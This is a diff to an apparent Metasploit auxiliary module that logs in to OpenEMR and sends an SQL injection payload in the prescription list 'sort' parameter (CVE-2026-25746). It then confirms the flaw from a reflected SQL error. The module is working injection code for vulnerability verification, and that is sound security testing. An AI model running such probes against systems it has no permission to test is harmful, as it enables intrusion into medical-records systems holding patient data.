@@ -1,8 +1,3 @@
-##
-# This module requires Metasploit: https://metasploit.com/download
-# Current source: https://github.com/rapid7/metasploit-framework
-##
-
 class MetasploitModule < Msf::Auxiliary
   include Msf::Exploit::Remote::HttpClient
   include Msf::Auxiliary::Report
@@ -14,21 +9,25 @@ class MetasploitModule < Msf::Auxiliary
         'Name' => 'OpenEMR prior to 8.0.0 Authenticated SQL Injection in Prescription List sort',
         'Description' => %q{
           Authenticated SQL injection (CWE-89) in OpenEMR prior to 8.0.0.
-          C_Prescription::list_action (Prescription::prescriptions_factory) concatenates the
-          GET 'sort' parameter into an ORDER BY clause without sanitization, reachable at
-          /controller.php?prescription=&list=&id=<pid>&sort=<inj>. An authenticated user with
-          the patients/rx ACL can inject SQL (error/boolean/time based). This module confirms
-          the vulnerability read-only via a reflected SQL error referencing a non-existent
-          table name injected into the sort parameter.
+          C_Prescription::list_action (Prescription::prescriptions_factory)
+          concatenates the GET 'sort' parameter into an ORDER BY clause without
+          sanitization, reachable at
+          /controller.php?prescription=&list=&id=<pid>&sort=<inj>. An
+          authenticated user with the patients/rx ACL can inject SQL
+          (error/boolean/time based). This module confirms the vulnerability
+          read-only via a reflected SQL error referencing an injected
+          non-existent table name.
         },
         'Author' => [
-          'ChrisSub08', # original PoC author
-          'Rezwanul Haque', # module author
+          'ChrisSub08', # Original PoC author
+          'Rezwanul Haque', # Module author
           'AMENDER'
         ],
         'License' => MSF_LICENSE,
         'References' => [
-          ['CVE', '2026-25746']
+          ['CVE', '2026-25746'],
+          ['URL', 'https://nvd.nist.gov/vuln/detail/CVE-2026-25746'],
+          ['URL', 'https://github.com/ChrisSub08/CVE-2026-25746_SqlInjectionVulnerabilityOpenEMR7.0.4']
         ],
         'DisclosureDate' => 'Feb 25, 2026',
         'Notes' => {
@@ -41,42 +40,51 @@ class MetasploitModule < Msf::Auxiliary
 
     register_options(
       [
-        Opt::RPORT(80),
-        OptString.new('TARGETURI', [true, 'Base path to the OpenEMR application', '/']),
+        OptString.new('TARGETURI', [true, 'The base path to the OpenEMR installation', '/']),
         OptString.new('USERNAME', [true, 'Username to authenticate with', 'admin']),
         OptString.new('PASSWORD', [false, 'Password to authenticate with', '']),
         OptString.new('SITE', [true, 'OpenEMR site identifier', 'default']),
-        OptInt.new('PID', [true, 'Patient ID whose prescription list to target', 1])
+        OptInt.new('PID', [true, 'Patient ID to target for the prescription list', 1])
       ]
     )
   end
 
-  # Unique non-existent table name injected into the sort parameter. When reflected
-  # inside the SQL error it proves the injection reached the ORDER BY clause.
-  MARKER = 'amndr_no_such_tbl_x7'.freeze
+  # Marker: injected non-existent table name whose reflected SQL error confirms injection.
+  SQLI_MARKER = 'amndr_no_such_tbl_x7'.freeze
 
-  def fail_marker?(body)
-    return true if body.nil?
+  # Merge two Set-Cookie style strings ("k=v; k2=v2") keeping the newest value per key.
+  def merge_cookies(current, fresh)
+    jar = {}
+    [current, fresh].each do |blob|
+      next if blob.nil? || blob.empty?
 
-    body.include?('Site ID is missing') ||
-      body.include?('login_screen.php') ||
-      body.include?('session timeout') ||
-      body.downcase.include?('authentication')
+      blob.split(/;\s*/).each do |pair|
+        key, value = pair.split('=', 2)
+        next if key.nil? || key.strip.empty?
+
+        jar[key.strip] = value.to_s
+      end
+    end
+    jar.map { |k, v| "#{k}=#{v}" }.join('; ')
   end
 
-  # Phase 0: seed a PHP session by hitting the login screen.
   def seed_session
     res = send_request_cgi(
       'method' => 'GET',
-      'uri' => normalize_uri(target_uri.path, 'interface', 'login_screen.php'),
+      'uri' => normalize_uri(target_uri.path, 'interface', 'login', 'login_screen.php'),
       'vars_get' => { 'site' => datastore['SITE'] }
     )
-    return nil unless res
 
-    res.get_cookies
+    unless res
+      print_error('No response seeding the PHP session (login_screen.php).')
+      return nil
+    end
+
+    # A session cookie here is nice-to-have; main_screen.php will also issue one
+    # on login, so proceed even when login_screen.php does not set one.
+    res.get_cookies.to_s
   end
 
-  # Phase 1: POST the login. On success OpenEMR 302s to main.php?token_main=...
   def authenticate(cookies)
     res = send_request_cgi(
       'method' => 'POST',
@@ -96,93 +104,70 @@ class MetasploitModule < Msf::Auxiliary
     )
 
     unless res
-      print_error('No response to login request')
-      return nil
-    end
-
-    unless [200, 301, 302, 303].include?(res.code)
-      print_error("Unexpected HTTP code #{res.code} during login")
+      print_error('No response to the login request (main_screen.php).')
       return nil
     end
 
     location = res.headers['Location'].to_s
+    body = res.body.to_s
 
-    if location.include?('login_screen.php') || location.include?('error=1') ||
-       res.body.to_s.include?('login_screen.php')
-      print_error('Login failed - check USERNAME/PASSWORD/SITE')
+    if location =~ %r{login_screen\.php} || location.include?('error=1') ||
+       body =~ %r{login_screen\.php} || body.include?('error=1')
+      print_error('Authentication failed: redirected back to the login screen.')
       return nil
     end
 
-    # refresh the session id (it rotates after login)
-    new_cookies = res.get_cookies
-    cookies = new_cookies unless new_cookies.to_s.empty?
-
-    unless location.include?('token_main')
-      print_error('Login did not redirect to main.php?token_main (two-phase login not satisfied)')
+    unless [200, 301, 302, 303].include?(res.code)
+      print_error("Unexpected HTTP response during login (code #{res.code}).")
       return nil
     end
 
-    [cookies, location]
-  end
+    # The PHP session id rotates on successful login -- merge in the fresh cookie.
+    cookies = merge_cookies(cookies, res.get_cookies.to_s)
 
-  # Phase 2: finalize the session by fetching the token_main redirect target.
-  def finalize_session(cookies, location)
-    uri =
-      if location.start_with?('http')
-        location
-      else
-        normalize_uri(target_uri.path, 'interface', 'main', location.sub(%r{^/?interface/main/}, ''))
+    # Two-phase login (OpenEMR 7.0.3+): fetch the main.php?token_main=... redirect
+    # to finalize the authenticated session. Only attempt when present.
+    query = parse_location_query(location)
+    if query.key?('token_main') || location.include?('main.php')
+      finalize = send_request_cgi(
+        'method' => 'GET',
+        'uri' => normalize_uri(target_uri.path, 'interface', 'main', 'main.php'),
+        'cookie' => cookies,
+        'vars_get' => query
+      )
+
+      if finalize
+        cookies = merge_cookies(cookies, finalize.get_cookies.to_s)
       end
-
-    # Rebuild robustly: strip any leading path, keep query, route under interface/main
-    query = location.include?('?') ? location.split('?', 2).last : ''
-
-    res = send_request_cgi(
-      'method' => 'GET',
-      'uri' => normalize_uri(target_uri.path, 'interface', 'main', 'main.php'),
-      'cookie' => cookies,
-      'vars_get' => parse_query(query)
-    )
-
-    unless res
-      print_error('No response finalizing session')
-      return nil
     end
 
-    new_cookies = res.get_cookies
-    cookies = new_cookies unless new_cookies.to_s.empty?
     cookies
   end
 
-  def parse_query(query)
-    vars = {}
-    query.to_s.split('&').each do |pair|
-      k, v = pair.split('=', 2)
-      next if k.nil? || k.empty?
+  # Extract the query parameters from a redirect Location so the token_main value is
+  # threaded into the finalizing GET to main.php.
+  def parse_location_query(location)
+    params = {}
+    query = location.to_s.split('?', 2)[1]
+    return params unless query
 
-      vars[k] = v.to_s
+    query.split('&').each do |pair|
+      key, value = pair.split('=', 2)
+      next if key.nil? || key.empty?
+
+      params[key] = value.nil? ? '' : value
     end
-    vars
+    params
   end
 
   def run
     cookies = seed_session
-    if cookies.nil?
-      print_error('Failed to seed PHP session from login_screen.php')
-      return
-    end
-
-    auth = authenticate(cookies)
-    return if auth.nil?
-
-    cookies, location = auth
-
-    cookies = finalize_session(cookies, location)
     return if cookies.nil?
 
-    print_status('Authenticated and session finalized; sending SQL injection probe')
+    cookies = authenticate(cookies)
+    return if cookies.nil?
 
-    injection = "(SELECT 1 FROM #{MARKER})"
+    print_status('Authenticated session established; sending SQL injection probe...')
 
     res = send_request_cgi(
       'method' => 'GET',
@@ -192,41 +177,42 @@ class MetasploitModule < Msf::Auxiliary
         'prescription' => '',
         'list' => '',
         'id' => datastore['PID'].to_s,
-        'sort' => injection,
+        'sort' => "(SELECT 1 FROM #{SQLI_MARKER})",
         'site' => datastore['SITE']
       }
     )
 
     unless res
-      print_error('No response to injection request')
+      print_error('No response to the SQL injection probe.')
       return
     end
 
     body = res.body.to_s
 
-    if fail_marker?(body)
-      print_error('Response indicates session/auth failure or missing site context (not real evidence)')
+    if body.include?('Site ID is missing') ||
+       body =~ %r{login_screen\.php} ||
+       body =~ /session\s*timeout/i
+      print_error('Request failed: session not valid (login/timeout/site error page returned).')
       return
     end
 
-    unless body.include?('SQL Statement failed') && body.include?(MARKER)
-      print_error('No reflected SQL error referencing the injected marker - target not vulnerable or not reachable')
+    unless (body.include?('SQL Statement failed') || body =~ /query failed/i) && body.include?(SQLI_MARKER)
+      print_error('Target does not appear vulnerable: expected SQL error marker not reflected.')
       return
     end
 
-    print_good('SQL injection confirmed in Prescription list sort parameter (CVE-2026-25746)')
-    print_good("Reflected SQL error references injected marker table '#{MARKER}':")
+    evidence = body[/SQL Statement failed[^\n<]*#{Regexp.escape(SQLI_MARKER)}[^\n<]*/i] ||
+               body[/[^\n<]*#{Regexp.escape(SQLI_MARKER)}[^\n<]*/i] ||
+               "SQL error reflecting injected table '#{SQLI_MARKER}'"
 
-    snippet = body[/.{0,120}#{Regexp.escape(MARKER)}.{0,120}/m]
-    print_line(snippet.strip) if snippet
+    print_good("Vulnerable to CVE-2026-25746 (SQLi in prescription list sort): #{evidence.strip}")
 
     report_vuln(
       host: rhost,
       port: rport,
-      proto: 'tcp',
-      name: 'OpenEMR Authenticated SQL Injection (Prescription sort)',
+      name: 'OpenEMR Authenticated SQL Injection (CVE-2026-25746)',
       refs: references,
-      info: "Reflected SQL error referencing injected marker #{MARKER}"
+      info: "Injected table marker '#{SQLI_MARKER}' reflected in SQL error via controller.php sort parameter"
     )
   end
 end
